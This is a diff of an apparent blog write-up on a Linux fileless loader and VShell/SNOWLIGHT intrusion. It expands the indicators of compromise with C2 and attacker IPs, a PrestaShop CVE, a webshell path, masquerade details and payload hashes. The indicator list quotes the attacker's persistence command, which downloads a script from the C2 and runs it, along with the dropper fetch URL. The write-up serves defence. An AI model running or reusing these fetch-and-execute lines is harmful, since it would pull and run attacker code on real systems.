@@ -15,7 +15,7 @@ This one started as an incident and turned into a weekend rabbit hole. A Linux s
 
 Everything below is **static analysis only**, done in an isolated Exegol container. Nothing was detonated against a live C2.
 
-I've also kept the victim out of it entirely - no names, no hostnames, no customer-identifying URLs. The only infrastructure named here is the attacker's.
+![cover](/assets/img/fileless-loader-nps-rat/cover.png)
 
 # Summary
 
@@ -179,24 +179,56 @@ Static analysis has a ceiling, and I'd rather name it than paper over it. The **
 
 # Indicators of Compromise
 
+**Initial access**
+
+- CVE-2026-54159 — PHP object injection in PrestaShop `ps_facetedsearch` (>= 3.0.0, < 4.0.4), unauthenticated RCE, exploited as a 0-day. Fixed in 4.0.4. ([GHSA-m5f5-28qr-9g9r](https://github.com/advisories/GHSA-m5f5-28qr-9g9r))
+- Exploitation source: `13.250.207.208` (sent the `ps_facetedsearch` deserialization request)
+- Connectivity-check IPs seen in attacker commands: `23.151.104.249`, `44.222.248.204`
+
 **Network**
 
 - C2: `193.239.86.140:443` (also `:9191`, nps web console behind HTTP Basic / NGINX)
 - Hosting: M247 (AS9009), Hong Kong
-- Loader endpoint: `GET /slt`; dropper fetch: `GET /?h=<ip>&p=443&t=tcp&a=<arch>&stage=true`
+- Loader endpoint: `GET /slt`
+- Dropper fetch: `GET /?h=193.239.86.140&p=443&t=tcp&a=<arch>&stage=true` — `<arch>` one of `l64` (linux_amd64), `l32` (linux_i386), `a64` (linux_arm64), `a32` (linux_arm), `w64` (windows_amd64), `w32` (windows_i386)
 
 **Host artifacts**
 
 - Persistence: `curl … /slt -o /tmp/.slt; setsid sh /tmp/.slt`
+- Loader on disk: `/tmp/.slt`
 - Dropper filename on disk: `8a1736b5tcp` (from the loader)
-- Process masquerade: `[kworker/2]` via `prctl(PR_SET_NAME)`
+- Webshell dropped by the CVE-2026-54159 chain: `z.php` in `modules/ps_facetedsearch/`
+- Process masquerade: `[kworker/2]` via `prctl(PR_SET_NAME)` (a real kworker has an empty `/proc/<pid>/exe`)
 - Fileless execution: anonymous `mmap` RWX, no payload on disk
 - C2 registration: 40-byte frame, 3× `send()` (arch tag / big-endian port / NUL-padded IP)
 
-**Stage-2 payload hashes (SHA-256)**
+**File hashes (SHA-256)**
+
+- Stage-1 loader script (`/slt`): `177f2d79e33408fe4a04f4f9e76382168d2c3454c56b46b29c8bc1b6e647ab49`
+- Webshell `z.php`: `00ebe819ab51bf33cf2f5bc9b5fac4084f9e18f8a568fbc0d34f078a949e526b`
+
+SNOWLIGHT dropper:
+
+- linux_amd64: `f1fb5ec1fbbec957c09e6129650a12564b0b8a42369244e01e335d3d73f8d8d0`
+- linux_i386: `79dd6c9aff75a3c13fec5b75b513f12f86b1b2bbd281eda04832075fa16ebcf0`
+- linux_arm64: `42a3cc125ca4abe72851e87929a2258c52335fb122f4b4257577219bbd0324f3`
+- linux_arm: `5ed54f839da921f93a0187399de4339bb38a7c827c8593c2115a0bb4912ee9dc`
+- windows_amd64: `8e288fb76e1552b2c695e2e77ba1eee4fd55056c292cf2e5138e773bacbb09a5`
+- windows_i386: `1c5274e8464c3f70075d52d6d4d72c6f6aa8c1a8c917f3a690e95fc37633b910`
+
+VShell payload, as streamed by the C2 (raw):
 
 - `l64`: `a4be8f430cae6901068262ec78788a1fa0ae227397efcb02a4465eedae541795`
 - `l32`: `83f5a5efa76137601674025d65a6846cc5cb55722fc663795d6702aecdcf16ea`
+
+VShell payload, after decoding (self-reports v3.0.2):
+
+- `l64`: `e3247e92233fb8487d5d440cdf25d602caf9d6add7a7807ef1f51761432e5393`
+- `l32`: `bc35bcfcc631ce2384b47d5ea1998397ed2165d827c22a949ef95c555eaca465`
+- `a64`: `f941409e92646e2c28fb15be72d544a8e28868c754d478e2cdf5f890c1390dbf`
+- `a32`: `8293c23545ebe28fed3401e69747d87fabe54fbe76125bf7f52fdc05beb4512d`
+- `w64`: `387276e3786780ad695e8b6759166071a809843578dc5e9d6e584431bb8185da`
+- `w32`: `c334006c4c4c05bb2eebdee1810fdd9d68e20d400387aa5b37d7ca26945a9c4d`
 
 **Payload fingerprints**
 
